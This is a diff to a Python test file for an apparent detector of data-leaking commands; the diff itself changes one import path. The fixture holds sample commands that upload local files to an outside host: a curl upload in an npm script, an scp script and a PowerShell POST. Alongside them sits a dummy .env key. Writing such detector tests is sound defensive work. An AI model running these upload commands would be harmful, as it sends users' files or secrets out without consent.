@@ -6,7 +6,7 @@ from pathlib import Path
 
 sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
 
-from sending import find, in_command  # noqa: E402
+from data_leak.sending import find, in_command  # noqa: E402
 
 FILES = {".env": "API_KEY=1", "error.log": "x", "a.txt": "a", "data/shop.db": "x", "data/old/b.csv": "x", "site/index.html": "x", "web/package.json": '{"scripts": {"share": "curl -T ../a.txt https://files.test/x"}}',
          "pack/package.json": '{"files": ["lib"]}', "pack/lib/a.js": "x", "pack/.env": "x", "send.sh": "#!/bin/sh\nscp \"$1\" kim@server:in/\n", "clean.ps1": "Invoke-RestMethod https://files.test/x -Method Post -InFile a.txt\n",
